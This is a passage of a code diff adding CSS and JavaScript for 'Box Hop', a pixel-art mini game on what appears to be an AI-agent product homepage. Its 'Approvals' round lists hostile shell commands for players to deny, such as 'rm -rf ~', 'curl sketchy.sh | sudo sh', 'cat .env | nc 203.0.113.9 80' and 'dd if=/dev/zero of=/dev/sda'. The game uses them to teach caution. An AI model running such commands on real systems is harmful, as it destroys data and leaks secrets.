@@ -892,6 +892,82 @@ footer { border-top: none; }
   .p-L, .p-E, .scene .drop, .scene .tw, .scene .p-1, .scene .p-3, .parade .hop { animation: none; }
   .scene .p-2, .scene .p-4 { display: none; }
 }
+
+/* Box Hop: the mini game behind the hero robot (game-v7.js) */
+
+/* the way in: an invisible button over the robot, with a small pixel label */
+.play-bot { position: absolute; left: calc(var(--u) * 14); top: calc(var(--u) * 1); width: calc(var(--u) * 16); height: calc(var(--u) * 17); z-index: 2; border: 0; background: none; cursor: pointer; }
+.play-bot:focus-visible { outline: 2px solid var(--accent); outline-offset: 2px; }
+.play-tip { position: absolute; right: calc(100% + 2px); top: calc(var(--u) * 3); padding: 3px 9px 4px; background: var(--ink); color: #fff; font-family: var(--pixel); font-size: 14px; line-height: 1.2; white-space: nowrap; pointer-events: none; opacity: 0; transform: translateX(6px); transition: opacity .15s steps(2), transform .15s steps(3); }
+.play-tip::after { content: ""; position: absolute; left: 100%; top: 50%; width: 4px; height: 4px; margin-top: -2px; background: var(--ink); }
+.play-bot:hover .play-tip, .play-bot:focus-visible .play-tip, .play-bot.hint .play-tip { opacity: 1; transform: none; }
+.scene [data-px="bot"] svg { transition: transform .12s steps(2); }
+
+/* the robot hops around the pile and talks (game-v7.js sets --bx / --by, in scene pixels) */
+.scene [data-px="bot"], .play-bot { translate: calc(var(--u) * var(--bx, 0)) calc(var(--u) * var(--by, 0)); }
+.play-say { display: none; position: absolute; left: 50%; bottom: calc(100% + 16px); transform: translateX(-50%); min-width: 44px; min-height: 44px; padding: 11px 18px 13px; border: 3px solid var(--ink); background: #fff; box-shadow: 4px 4px 0 var(--ink); color: var(--ink); font-family: var(--pixel); font-size: 23px; line-height: 1.1; text-align: left; white-space: nowrap; pointer-events: none; }
+.play-say::after { content: ""; position: absolute; left: 50%; top: calc(100% + 3px); width: 12px; height: 12px; margin-left: -6px; background: var(--ink); clip-path: polygon(0 0, 100% 0, 100% 33.4%, 66.7% 33.4%, 66.7% 66.7%, 33.4% 66.7%, 33.4% 100%, 0 100%); }
+.play-bot.say .play-say { display: block; }
+.play-bot.say .play-tip { display: none; }
+@media (max-width: 900px) { .play-say { font-size: 17px; padding: 7px 12px 9px; min-height: 38px; } }
+.scene.hot [data-px="bot"] svg { transform: translateY(calc(var(--u) * -1)); }
+
+/* the hero is the stage: the copy steps out, the pile shrinks into its corner (game-v7.js moves it)
+   and a transparent canvas covers the hero, so the pixel field stays behind the game */
+.hero.gm-on { position: relative; }
+.hero.gm-on .hero-copy { visibility: hidden; pointer-events: none; animation: gm-out .32s steps(4) both; }
+.hero.gm-on .scene .tw, .hero.gm-on .play-tip { visibility: hidden; }
+.hero.gm-back .hero-copy { animation: gm-back .36s steps(4) both; }
+.hero.gm-compact .hero-top { display: none; }
+@keyframes gm-out { from { opacity: 1; visibility: visible; } to { opacity: 0; visibility: hidden; } }
+@keyframes gm-back { from { opacity: 0; } }
+.gm[hidden] { display: none; }
+.gm.wide { position: absolute; left: 0; right: 0; top: 0; z-index: 3; }
+.gm:not(.wide) { margin-bottom: 8px; }
+.gm:not(.wide) .gm-cv { background: rgb(246 246 243 / .8); }   /* narrow: the field runs right behind the wall, so calm it */
+.gm-cv { display: block; image-rendering: pixelated; outline: none; touch-action: none; }
+
+/* status strip: under the ground line on wide screens, under the stage on narrow ones */
+.gm-hud { display: flex; align-items: center; gap: 10px 18px; font-family: var(--pixel); font-size: 14px; color: var(--ink); white-space: nowrap; animation: gm-back .4s steps(4) .3s both; }
+.gm.wide .gm-hud { position: absolute; bottom: 0; }
+.gm:not(.wide) .gm-hud { flex-wrap: wrap; margin-top: 12px; }
+.gm-name { font-weight: 500; font-size: 16px; }
+.gm-goals { display: flex; gap: 12px; font-size: 13px; color: var(--muted); }
+.gm-goals i { display: flex; align-items: center; gap: 6px; font-style: normal; }
+.gm-goals i::before { content: ""; width: 7px; height: 7px; background: var(--dash); }
+.gm-goals i.ok { color: var(--ink); }
+.gm-goals i.ok::before { background: #28a745; }
+.gm-keys { display: flex; gap: 16px; margin-left: 14px; font-family: var(--sans); font-size: 13px; color: var(--muted); }
+.gm-keys span { display: flex; align-items: center; }
+.gm-keys kbd { min-width: 22px; margin-right: 4px; padding: 0 6px; border: 1px solid var(--ink); background: var(--panel); color: var(--ink); font-family: var(--mono); font-size: 11.5px; line-height: 18px; text-align: center; }
+.gm-keys kbd:last-of-type { margin-right: 7px; }
+.gm-side { display: flex; align-items: center; gap: 10px; margin-left: auto; }
+.gm-lives { display: flex; gap: 5px; }
+.gm-lives .px { --u: 1.5px; }
+.gm-lives .lost { opacity: .2; }
+.gm-score { min-width: 4ch; text-align: right; font-variant-numeric: tabular-nums; }
+.gm-btn { height: 28px; padding: 0 10px; border: 0; background: var(--ink); color: #f4f4f1; font-family: var(--pixel); font-size: 13px; cursor: pointer;
+  clip-path: polygon(0 2px, 2px 2px, 2px 0, calc(100% - 2px) 0, calc(100% - 2px) 2px, 100% 2px, 100% calc(100% - 2px), calc(100% - 2px) calc(100% - 2px), calc(100% - 2px) 100%, 2px 100%, 2px calc(100% - 2px), 0 calc(100% - 2px)); }
+.gm-btn:hover { background: var(--ink-2); }
+.gm-btn:focus-visible { outline: none; background: var(--accent); }
+.gm-x { display: grid; place-items: center; width: 28px; padding: 0; }
+.gm-x .px { --u: 2px; }
+.gm-x .p-k { fill: #f4f4f1; }
+.gm-pad { display: none; gap: 10px; }
+.gm-pad button { display: grid; place-items: center; width: 60px; height: 44px; border: 2px solid var(--ink); background: var(--panel); box-shadow: 3px 3px 0 var(--ink); font-family: var(--pixel); font-size: 16px; color: var(--ink); touch-action: none; user-select: none; -webkit-user-select: none; }
+.gm-pad button:active { transform: translate(3px, 3px); box-shadow: none; }
+.gm-pad .px { --u: 3px; }
+.gm-pad .flip { transform: scaleX(-1); }
+.gm-pad .gm-act { width: 92px; margin-left: 14px; background: var(--accent); color: #fff; }
+@media (pointer: coarse) {
+  .gm-keys { display: none; }
+  .gm-pad { display: flex; margin-left: 14px; }
+  .gm:not(.wide) .gm-pad { order: 3; width: 100%; margin: 4px 0 0; }
+  .gm:not(.wide) .gm-pad .gm-act { margin-left: auto; }
+}
+@media (max-width: 1080px) { .gm-k3 { display: none !important; } }
+@media (max-width: 520px) { .gm-name { display: none; } .gm-goals i { font-size: 0; gap: 0; } .gm-goals { gap: 5px; } .gm-hud { gap: 10px 12px; } }
+@media (prefers-reduced-motion: reduce) { .hero.gm-on .hero-copy, .hero.gm-back .hero-copy, .gm-hud { animation: none; } }
 </style>
 </head>
 <body>
@@ -1779,7 +1855,7 @@ footer { border-top: none; }
       el.innerHTML = svg(el.dataset.px);
     });
   }
-  window.PX = { svg: svg, fill: fill };
+  window.PX = { svg: svg, fill: fill, S: S };
 
   /* ── hero scene: your coordinator on a stack of boxes, an agent in each ── */
   (function () {
@@ -1937,6 +2013,770 @@ footer { border-top: none; }
     resize();
     if (RM) draw(2.4); else start();
   })();
+})();
+</script>
+<script>
+/* AgentBox Home v7: Box Hop, the mini game that lives in the hero.
+   Click the robot: the headline steps out, the pile of boxes shrinks into the corner with
+   the robot still on top, and a wall of screens drops into the hero. Jump into a lit screen
+   while the other screens throw things at you; each lit screen holds one of three mini games
+   (Teleport, Approvals, Boxes), played on one big screen that grows out of the one you entered.
+   The stage is a transparent canvas over the hero, so the page's pixel field stays behind it. */
+(function () {
+  var PX = window.PX, scene = document.getElementById('scene'), hero = scene && scene.closest('.hero-top'), sec = hero && hero.closest('.hero');
+  if (!PX || !PX.S || !sec) return;
+  var S = PX.S, copy = hero.querySelector('.hero-copy');
+  var RM = window.matchMedia('(prefers-reduced-motion: reduce)').matches;
+  var TOUCH = window.matchMedia('(pointer: coarse)').matches;
+  // mini games keep their own 320x200 space; the wall takes whatever the hero gives it
+  var MW = 320, MH = 200, FLOOR = 178, BW = 28, BH = 14;
+  var W = 320, H = 200, GROUND = 180, OX = 0, pile = null, pileOn = false, compact = false, k = 1, km = 1, dpr = 1;
+  var C = {
+    ink: '#16181c', muted: '#6b717b', dash: '#c9c9c1',
+    green: '#128a4f', run: '#28a745', amber: '#e0a526', blue: '#2f6ad0', violet: '#6250d6', red: '#d64545',
+    light: '#d6d6cf', mid: '#a9aeb5', off: '#232830', glare: '#39404a',
+    scr: '#0d1512', lit: '#0f2a1c', phos: '#6fe3a1', dim: '#2b5540', pale: '#d9f2e4', hot: '#ff6b5e', warn: '#3b1616'
+  };
+  var OWNERS = ['#35c97e', '#5b93f0', '#8c7cf0', '#e0a526'];
+
+  /* ── sprites ── */
+  S.gmArrow = ['...k...', '..kk...', '.kkkkkk', 'kkkkkkk', '.kkkkkk', '..kk...', '...k...'];
+  S.gmX = ['kk...kk', 'kkk.kkk', '.kkkkk.', '..kkk..', '.kkkkk.', 'kkk.kkk', 'kk...kk'];
+  var BOT = [
+    '......LL......',
+    '......kk......',
+    '...kkkkkkkk...',
+    '..kcccccccck..',
+    '..kcEEccEEck..',
+    '..kcEEccEEck..',
+    '..kcccccccck..',
+    '..kcckkkkcck..',
+    '...kkkkkkkk...',
+    '..kkkkkkkkkk..',
+    '.kkddddddddkk.',
+    '.kkddccccddkk.',
+    '.cckkkkkkkkcc.'
+  ];
+  var LEGS = {
+    stand: ['...kk....kk...', '..kkk....kkk..'],
+    run1: ['..kk......kk..', '.kkk......kkk.'],
+    run2: ['....kk..kk....', '...kkk..kkk...'],
+    jump: ['..kk......kk..', '..k........k..']
+  };
+  var BUG = ['k.k...k.k', '.k.kkk.k.', '..krrrk..', 'kkrkrkrkk', '..krrrk..', 'kkrkrkrkk', '..krrrk..', '.k.kkk.k.', 'k.......k'];
+  var ERR = ['kkkkkkkkk', 'krrrrrrrk', 'kkkkkkkkk', 'kwrwwwrwk', 'kwwrwrwwk', 'kwwwrwwwk', 'kwwrwrwwk', 'kwrwwwrwk', 'kkkkkkkkk'];
+  var CONF = ['kkkkkkkkkkk', 'kaaaaaaaaak', 'kaaakaaakak', 'kaakaaakaak', 'kakaaakaaak', 'kaakaaakaak', 'kaaakaaakak', 'kaaaaaaaaak', 'kkkkkkkkkkk'];
+  var SWEEP = ['......LL........', '......kk........', '.kkkkkkkkkkkkkk.', 'kmmmmmmmmmmmmmmk', 'kmkkmmmmmmmmkkmk', 'kmmmmmmmmmmmmmmk', 'kkkkkkkkkkkkkkkk'];
+  var BRISTLE = ['a.a.a.a.a.a.a.a.', '.a.a.a.a.a.a.a.a'];
+  // the hero's pile of boxes, in the hero scene's own grid: x, y, owner colour, status light
+  var PILE = [[2, 43, '#128a4f', '#28a745'], [16, 43, '#2f6ad0', '#e0a526'], [30, 43, '#128a4f', '#28a745'],
+    [9, 30, '#6250d6', '#6250d6'], [23, 30, '#b07d12', '#28a745'], [16, 17, '#128a4f', '#28a745']];
+
+  function shade(hex) {
+    var n = parseInt(hex.slice(1), 16);
+    return 'rgb(' + Math.round((n >> 16) * .74) + ',' + Math.round((n >> 8 & 255) * .74) + ',' + Math.round((n & 255) * .74) + ')';
+  }
+  function light(c, led) { c = c || C.green; return { k: C.ink, w: '#fff', c: c, d: shade(c), g: C.green, a: C.amber, b: C.blue, v: C.violet, l: C.light, m: C.mid, L: led || C.run, E: C.ink, r: C.red }; }
+  function dark(c, led) { c = c || OWNERS[0]; return { k: C.pale, w: C.scr, c: c, d: shade(c), g: C.phos, a: C.amber, l: C.dim, m: C.dim, L: led || C.phos, E: C.scr, r: C.hot }; }
+  function mk(rows, pal) {
+    var c = document.createElement('canvas'); c.width = rows[0].length; c.height = rows.length;
+    var x = c.getContext('2d');
+    rows.forEach(function (row, y) {
+      for (var i = 0; i < row.length; i++) { var col = pal[row[i]]; if (col) { x.fillStyle = col; x.fillRect(i, y, 1, 1); } }
+    });
+    return c;
+  }
+  var SP = {}, scan = null;
+  function buildSprites() {
+    Object.keys(LEGS).forEach(function (f) {
+      SP['bot-' + f] = mk(BOT.concat(LEGS[f]), light());
+      SP['dbot-' + f] = mk(BOT.concat(LEGS[f]), dark());
+    });
+    SP.items = [mk(BUG, light()), mk(ERR, light()), mk(CONF, light())];
+    SP.sweep = BRISTLE.map(function (b) { return mk(SWEEP.concat([b]), light(0, C.amber)); });
+    var ph = { k: C.phos, w: C.lit, g: C.phos, a: C.amber };
+    SP.icons = [mk(S.file, ph), mk(S.check, ph), mk(S.boxes, ph)];
+    SP.file = mk(S.file, dark()); SP.dbug = mk(BUG, dark());
+    SP.laptop = mk(S.laptop, dark()); SP.dbox = mk(S.box, dark());
+    SP.pile = PILE.map(function (b) { return mk(S.box, light(b[2], b[3])); });
+    scan = document.createElement('canvas'); scan.width = MW; scan.height = MH;
+    var x = scan.getContext('2d'); x.fillStyle = 'rgba(255,255,255,.035)';
+    for (var y = 0; y < MH; y += 2) x.fillRect(0, y, MW, 1);
+    // one screen on its stand and shelf; the case starts 3px in, the shelf overhangs it
+    var c = SP.mon = document.createElement('canvas'); c.width = 46; c.height = 48;
+    var b = c.getContext('2d'), mx = 3;
+    b.fillStyle = C.ink; b.fillRect(mx + 1, 0, 38, 28); b.fillRect(mx, 1, 40, 26);
+    b.fillStyle = '#fff'; b.fillRect(mx + 1, 1, 38, 26);
+    b.fillStyle = C.light; b.fillRect(mx + 1, 24, 38, 3);
+    b.fillStyle = C.ink; b.fillRect(mx + 3, 3, 34, 20);
+    b.fillStyle = C.mid; b.fillRect(mx + 5, 25, 8, 1);
+    b.fillStyle = C.ink; b.fillRect(mx + 17, 28, 6, 12); b.fillRect(mx + 12, 40, 16, 2);
+    b.fillStyle = C.mid; b.fillRect(mx + 19, 28, 2, 12);
+    b.fillStyle = C.ink; b.fillRect(0, 42, 46, 3);
+    b.fillStyle = C.light; b.fillRect(1, 43, 44, 1);
+    b.fillStyle = C.ink; b.fillRect(mx, 45, 2, 3); b.fillRect(mx + 38, 45, 2, 3);
+  }
+
+  /* ── the wall: three shelves of screens, placed from the ground up ── */
+  var ROWS = [[130, [66, 140, 214]], [82, [29, 103, 177, 251]], [34, [66, 140, 214]]];
+  var MONS = [], PLATS = [], IN_DUR = 1;
+  function place() {
+    MONS.length = 0; PLATS.length = 0;
+    ROWS.forEach(function (r) {
+      r[1].forEach(function (x) {
+        var ly = GROUND - r[0];
+        MONS.push({ x: x + OX, y: ly - 42, sx: x + OX + 4, sy: ly - 38, state: 'off', t: 0, game: 0 });
+        PLATS.push({ x: x + OX - 3, y: ly, w: 46 });
+      });
+    });
+    if (pile) PILE.forEach(function (b) { PLATS.push({ x: pile.x + b[0], y: pile.y + b[1], w: 12 }); });
+    IN_DUR = MONS.length * .05 + .3;
+  }
+
+  /* ── state ── */
+  var cv, g, els = {}, isOpen = false, seen = true, lastMs = 0, sceneAnim = null;
+  var st = 'title', inNext = 'title', T = 0, stT = 0, score = 0, lives = 3, done = [false, false, false], best = 0;
+  var bot, items = [], parts = [], floats = [], sw, litT = 0, thrT = 0, shake = 0, mini = null, enterM = null, result = null;
+  var K = {}, P = {};
+  try { best = +localStorage.getItem('agentbox-boxhop-best') || 0; } catch (e) {}
+
+  function clamp(v, a, b) { return v < a ? a : v > b ? b : v; }
+  function pick(a) { return a[(Math.random() * a.length) | 0]; }
+  function shuffle(a) { for (var i = a.length - 1; i > 0; i--) { var j = (Math.random() * (i + 1)) | 0, t = a[i]; a[i] = a[j]; a[j] = t; } return a; }
+  function wins() { return done.filter(Boolean).length; }
+  function puff(x, y, col, n) { for (var i = 0; i < n; i++) parts.push({ x: x, y: y, vx: (Math.random() - .5) * 90, vy: -Math.random() * 80 - 10, t: .35 + Math.random() * .25, c: col }); }
+  function say(s, x, y, col) { floats.push({ s: s, x: x, y: y, t: 0, c: col }); }
+  function saveBest() { if (score > best) { best = score; try { localStorage.setItem('agentbox-boxhop-best', best); } catch (e) {} } }
+
+  /* ── sound: off until asked for ── */
+  var AC = null, snd = false;
+  var SND = {
+    jump: [[330, .05], [494, .07]], hit: [[160, .09], [110, .16]], enter: [[392, .06], [523, .06], [659, .06], [784, .1]],
+    good: [[784, .05], [1047, .08]], bad: [[196, .1], [147, .16]], drop: [[220, .04]], win: [[523, .08], [659, .08], [784, .08], [1047, .22]]
+  };
+  function beep(name) {
+    if (!snd) return;
+    try {
+      AC = AC || new (window.AudioContext || window.webkitAudioContext)();
+      var at = AC.currentTime;
+      SND[name].forEach(function (n) {
+        var o = AC.createOscillator(), v = AC.createGain();
+        o.type = 'square'; o.frequency.value = n[0]; v.gain.value = .035;
+        o.connect(v); v.connect(AC.destination); o.start(at); o.stop(at + n[1]); at += n[1];
+      });
+    } catch (e) {}
+  }
+
+  /* ── game flow ── */
+  function resetWall() {
+    mini = null;
+    var p = pile ? PLATS[PLATS.length - 1] : null;   // the robot starts where the hero left it: on top of the pile
+    bot = { x: p ? p.x + 6 : OX + 160, y: p ? p.y : GROUND, vx: 0, vy: 0, on: true, plat: p, inv: 1.4, ko: false, stun: 0, drop: 0 };
+    MONS.forEach(function (m) { m.state = 'off'; m.t = 0; });
+    items = []; parts = []; floats = [];
+    sw = { on: false, warn: 0, x: 0, dir: 1, wait: 7 };
+    litT = .5; thrT = 2.4;
+  }
+  function dropIn(next) { resetWall(); st = 'in'; inNext = next; stT = 0; }   // the screens fall back into place, then `next`
+  function newGame() { score = 0; lives = 3; done = [false, false, false]; resetWall(); st = 'wall'; stT = 0; hud(); }
+  function over() { st = 'over'; stT = 0; saveBest(); }
+  function hurt() {
+    lives--; hud(); beep('hit');
+    bot.inv = 2; bot.ko = true; bot.on = false; bot.vy = -150; bot.stun = .45;
+    shake = RM ? 0 : .25; puff(bot.x, bot.y - 8, C.ink, 8); say('-1 checkpoint', bot.x, bot.y - 20, C.red);
+    if (lives <= 0) over();
+  }
+  function finish(won, msg, pts) {
+    result = { won: won, msg: msg, pts: pts || 0 }; st = 'result'; stT = 0;
+    if (won) { done[mini.id] = true; score += result.pts; beep('win'); } else { lives--; beep('bad'); }
+    hud();
+  }
+
+  function land(p) { bot.on = true; bot.plat = p; bot.vy = 0; bot.ko = false; if (p) bot.y = p.y; else bot.y = GROUND; }
+  function upBot(dt) {
+    var ax = (K.right ? 1 : 0) - (K.left ? 1 : 0);
+    if (bot.stun > 0) { bot.stun -= dt; ax = 0; }
+    bot.inv -= dt; bot.drop -= dt;
+    bot.vx = ax * 84;
+    if (P.act && bot.on && bot.stun <= 0) { bot.vy = -262; bot.on = false; beep('jump'); }
+    else if (K.down && bot.on && bot.plat) { bot.on = false; bot.drop = .2; bot.y += 2; }
+    bot.x = clamp(bot.x + bot.vx * dt, 7, W - 7);
+    if (bot.on) {
+      var p = bot.plat;
+      if (p && !(bot.x + 4 > p.x && bot.x - 4 < p.x + p.w)) bot.on = false;
+      return;
+    }
+    var py = bot.y;
+    bot.vy += 540 * dt; bot.y += bot.vy * dt;
+    if (bot.vy > 0 && !bot.ko && bot.drop <= 0) {
+      for (var i = 0; i < PLATS.length; i++) {
+        var q = PLATS[i];
+        if (py <= q.y && bot.y >= q.y && bot.x + 4 > q.x && bot.x - 4 < q.x + q.w) { land(q); return; }
+      }
+    }
+    if (bot.y >= GROUND) land(null);
+  }
+  function toss(m) {
+    var x = m.sx + 16, y = m.sy + 9, dy = bot.y - 8 - y, disc = 4900 + 520 * dy;
+    var tt = disc > 0 ? (70 + Math.sqrt(disc)) / 260 : .7;
+    items.push({ x: x, y: y, vx: clamp((bot.x - x) / tt, -120, 120) + (Math.random() - .5) * 40, vy: -70, kind: (Math.random() * 3) | 0 });
+  }
+  function upWall(dt) {
+    var w = wins(), i;
+    upBot(dt);
+    litT -= dt;
+    var lit = MONS.filter(function (m) { return m.state === 'lit'; });
+    if (litT <= 0 && lit.length < 2) {
+      var off = MONS.filter(function (m) { return m.state === 'off'; });
+      var left = [0, 1, 2].filter(function (n) { return !done[n] && !lit.some(function (m) { return m.game === n; }); });
+      if (!left.length) left = [0, 1, 2].filter(function (n) { return !done[n]; });
+      if (off.length && left.length) { var m1 = pick(off); m1.state = 'lit'; m1.t = 5.6 - w * .6; m1.game = pick(left); }
+      litT = 1.4;
+    }
+    thrT -= dt;
+    if (thrT <= 0) {
+      var off2 = MONS.filter(function (m) { return m.state === 'off'; });
+      if (off2.length) { var m2 = pick(off2); m2.state = 'warn'; m2.t = .8; }
+      thrT = (2.7 - w * .5) * (.75 + Math.random() * .5);
+    }
+    for (i = 0; i < MONS.length; i++) {
+      var m = MONS[i];
+      if (m.state === 'off') continue;
+      m.t -= dt;
+      if (m.t <= 0) { if (m.state === 'warn') toss(m); m.state = 'off'; }
+      else if (m.state === 'lit' && !bot.ko && bot.x > m.sx - 1 && bot.x < m.sx + 33 && bot.y - 11 > m.sy && bot.y - 11 < m.sy + 20) {
+        st = 'enter'; stT = 0; enterM = m; score += 100; hud(); beep('enter'); return;
+      }
+    }
+    for (i = items.length; i--;) {
+      var it = items[i];
+      it.vy += 260 * dt; it.x += it.vx * dt; it.y += it.vy * dt;
+      if (it.y > GROUND - 3) { puff(it.x, GROUND - 2, C.red, 5); items.splice(i, 1); }
+      else if (bot.inv <= 0 && Math.abs(it.x - bot.x) < 9 && it.y > bot.y - 17 && it.y < bot.y + 3) { items.splice(i, 1); hurt(); if (st !== 'wall') return; }
+    }
+    if (!sw.on) {
+      if (sw.warn > 0) { sw.warn -= dt; if (sw.warn <= 0) { sw.on = true; sw.x = sw.dir > 0 ? -18 : W + 2; } }
+      else { sw.wait -= dt; if (sw.wait <= 0) { sw.warn = 1.2; sw.dir = Math.random() < .5 ? 1 : -1; } }
+    } else {
+      sw.x += sw.dir * 60 * dt;
+      if (sw.x < -20 || sw.x > W + 4) { sw.on = false; sw.wait = 9 - w * 1.5 + Math.random() * 3; }
+      else if (bot.inv <= 0 && bot.y > GROUND - 9 && Math.abs(bot.x - (sw.x + 8)) < 12) hurt();
+    }
+  }
+  function upFx(dt) {
+    var i;
+    for (i = parts.length; i--;) { var p = parts[i]; p.t -= dt; p.vy += 300 * dt; p.x += p.vx * dt; p.y += p.vy * dt; if (p.t <= 0) parts.splice(i, 1); }
+    for (i = floats.length; i--;) { floats[i].t += dt; if (floats[i].t > .9) floats.splice(i, 1); }
+    if (shake > 0) shake -= dt;
+  }
+
+  /* ── the three mini games ── */
+  var SAFE = ['pnpm test', 'git status', 'npm run build', 'git commit -m "fix login"', 'ls src/', 'git push origin feat/login', 'pnpm lint --fix', 'cat README.md', 'git diff main', 'npm install zod'];
+  var RISKY = ['rm -rf ~', 'git push --force origin main', 'curl sketchy.sh | sudo sh', 'cat .env | nc 203.0.113.9 80', 'DROP TABLE users;', 'chmod -R 777 /', 'dd if=/dev/zero of=/dev/sda', 'aws s3 rb s3://prod --force'];
+  var MINIS = [
+    {
+      name: 'Teleport', goal: 'Catch 8 pieces of db-dump.sql in the box.', keys: 'Move with ← →. Let the bugs fall.',
+      init: function () { return { x: 160, got: 0, bugs: 0, drops: [], sp: .5, left: 34, lim: 34, moving: false }; },
+      update: function (m, dt) {
+        m.moving = !!K.left !== !!K.right;
+        m.x = clamp(m.x + ((K.right ? 1 : 0) - (K.left ? 1 : 0)) * 125 * dt, 12, MW - 12);
+        m.sp -= dt;
+        if (m.sp <= 0) {
+          m.drops.push({ x: 12 + Math.random() * (MW - 32), y: 38, v: 56 + m.got * 5 + Math.random() * 16, bug: Math.random() < .3 });
+          m.sp = .8 - m.got * .035;
+        }
+        for (var i = m.drops.length; i--;) {
+          var d = m.drops[i], bottom;
+          d.y += d.v * dt; bottom = d.y + 9;
+          if (bottom > FLOOR - 29 && bottom < FLOOR - 19 && Math.abs(d.x + 4 - m.x) < 11) {
+            m.drops.splice(i, 1);
+            if (d.bug) { m.bugs++; beep('bad'); shake = RM ? 0 : .2; say('bug!', m.x, FLOOR - 34, C.hot); }
+            else { m.got++; beep('good'); say(m.got + '/8', m.x, FLOOR - 34, C.phos); }
+          } else if (d.y > FLOOR - 9) { puff(d.x + 4, FLOOR - 2, d.bug ? C.hot : C.dim, 4); m.drops.splice(i, 1); }
+        }
+        m.left -= dt;
+        if (m.got >= 8) finish(true, 'db-dump.sql is in the box', 300 + Math.round(m.left) * 10);
+        else if (m.bugs >= 3) finish(false, 'Three bugs got into the box');
+        else if (m.left <= 0) finish(false, 'The transfer timed out');
+      },
+      draw: function (m) {
+        head(m, m.left / m.lim);
+        var i, x;
+        for (i = 0; i < 8; i++) { g.fillStyle = i < m.got ? C.phos : C.dim; g.fillRect(MW - 8 - (8 - i) * 9, 6, 7, 6); }
+        tx('db-dump.sql', MW - 86, 12, 8, C.pale, 'right', 'm');
+        tx('bugs', 108, 12, 7, C.dim, 'right', 's'); for (i = 0; i < 3; i++) { g.fillStyle = i < m.bugs ? C.hot : C.dim; g.fillRect(112 + i * 7, 7, 5, 5); }
+        g.fillStyle = C.dim; for (x = 0; x < MW; x += 6) g.fillRect(x, 35, 3, 1);
+        g.drawImage(SP.laptop, 6, 25); tx('your PC', 26, 32, 7, C.dim, 'left', 's');
+        m.drops.forEach(function (d) { g.drawImage(d.bug ? SP.dbug : SP.file, Math.round(d.x), Math.round(d.y)); });
+        g.fillStyle = C.dim; g.fillRect(0, FLOOR, MW, 1);
+        drawBot('dbot-', m.x, FLOOR, m.moving, false);
+        g.drawImage(SP.dbox, Math.round(m.x) - 6, FLOOR - 27);
+      }
+    },
+    {
+      name: 'Approvals', goal: 'Allow the safe commands. Deny the dangerous ones.', keys: '← denies, → allows. Get 8 right.', tap: 'Tap the left side to deny, the right to allow.',
+      init: function () {
+        var deck = shuffle(SAFE.slice()).slice(0, 6).map(function (c) { return [c, true]; })
+          .concat(shuffle(RISKY.slice()).slice(0, 6).map(function (c) { return [c, false]; }));
+        return { deck: shuffle(deck), i: 0, ok: 0, bad: 0, ct: 3.6, lim: 3.6, anim: null };
+      },
+      update: function (m, dt) {
+        if (m.anim) {
+          m.anim.t += dt;
+          if (m.anim.t > (m.anim.right ? .42 : 1)) {
+            m.anim = null; m.i++; m.lim = Math.max(1.9, 3.6 - m.ok * .2); m.ct = m.lim;
+            if (m.ok >= 8) finish(true, 'Eight right calls', 300 + (2 - m.bad) * 50);
+            else if (m.bad >= 3) finish(false, 'Three wrong calls');
+          }
+          return;
+        }
+        m.ct -= dt;
+        var c = m.deck[m.i % m.deck.length], ans = P.left ? false : P.right ? true : null;
+        if (ans === null && m.ct > 0) return;
+        var right = ans !== null && ans === c[1];
+        m.anim = { t: 0, ans: ans, right: right, why: ans === null ? 'Too slow' : right ? (ans ? 'Allowed' : 'Denied') : c[1] ? 'That one was safe' : 'That one was dangerous' };
+        if (right) { m.ok++; beep('good'); } else { m.bad++; beep('bad'); shake = RM ? 0 : .2; }
+      },
+      draw: function (m) {
+        head(m, m.anim ? 0 : m.ct / m.lim);
+        var c = m.deck[m.i % m.deck.length], a = m.anim, i, dx = 0, edge = C.phos;
+        tx(m.ok + '/8', MW - 8, 12, 9, C.pale, 'right');
+        tx('wrong', 108, 12, 7, C.dim, 'right', 's'); for (i = 0; i < 3; i++) { g.fillStyle = i < m.bad ? C.hot : C.dim; g.fillRect(112 + i * 7, 7, 5, 5); }
+        if (a) { edge = a.right ? C.phos : C.hot; if (a.ans !== null) dx = (a.ans ? 1 : -1) * Math.min(4, Math.floor(a.t * 22)) * 6; }
+        tx('box-2 asks the hub to run', MW / 2, 56, 8, C.dim, 'center', 's');
+        panel(50 + dx, 64, 220, 44, edge, '#0a110e');
+        g.font = '500 10px "Geist Mono", monospace';
+        tx(c[0], MW / 2 + dx, 90, g.measureText(c[0]).width > 200 ? 8 : 10, C.pale, 'center', 'm');
+        var dn = a && a.ans === false, al = a && a.ans === true;
+        panel(50, 128, 100, 26, C.hot, dn ? C.hot : '#0a110e'); tx('← Deny', 100, 145, 10, dn ? C.scr : C.hot, 'center');
+        panel(170, 128, 100, 26, C.phos, al ? C.phos : '#0a110e'); tx('Allow →', 220, 145, 10, al ? C.scr : C.phos, 'center');
+        if (a) tx(a.why, MW / 2, 174, 9, a.right ? C.phos : C.hot, 'center');
+      }
+    },
+    {
+      name: 'Boxes', goal: 'Stack 6 boxes to start them.', keys: 'Space drops the box. Land it on the one below.', tap: 'Tap to drop the box. Land it on the one below.',
+      init: function () { return { stack: [], miss: 0, cur: null, deb: [] }; },
+      update: function (m, dt) {
+        var n = m.stack.length, top = FLOOR - 6 - n * BH, c = m.cur, i;
+        if (!c) { var l = Math.random() < .5; c = m.cur = { x: l ? 14 : MW - 14 - BW, dir: l ? 1 : -1, y: top - 34, fall: false }; }
+        if (!c.fall) {
+          c.x += c.dir * (92 + n * 17) * dt;
+          if (c.x < 14) { c.x = 14; c.dir = 1; } else if (c.x > MW - 14 - BW) { c.x = MW - 14 - BW; c.dir = -1; }
+          if (P.act) { c.fall = true; beep('drop'); }
+        } else {
+          c.y += 330 * dt;
+          if (c.y + BH >= top) {
+            var ref = n ? m.stack[n - 1].x : MW / 2 - BW / 2;
+            if (Math.abs(c.x - ref) <= (n ? 13 : 44)) { m.stack.push({ x: Math.round(c.x) }); beep('good'); say('box-' + (n + 1) + ' running', c.x + BW / 2, top - BH - 6, C.phos); }
+            else { m.deb.push({ x: c.x, y: top - BH, vx: (c.x > ref ? 1 : -1) * 50, vy: -90, n: n }); m.miss++; beep('bad'); shake = RM ? 0 : .2; }
+            m.cur = null;
+          }
+        }
+        for (i = m.deb.length; i--;) { var d = m.deb[i]; d.vy += 420 * dt; d.x += d.vx * dt; d.y += d.vy * dt; if (d.y > MH) m.deb.splice(i, 1); }
+        if (m.stack.length >= 6) finish(true, 'Six boxes running', 300 + (3 - m.miss) * 40);
+        else if (m.miss >= 3) finish(false, 'Three boxes dropped');
+      },
+      draw: function (m) {
+        head(m, 0);
+        var n = m.stack.length, top = FLOOR - 6 - n * BH, i, y;
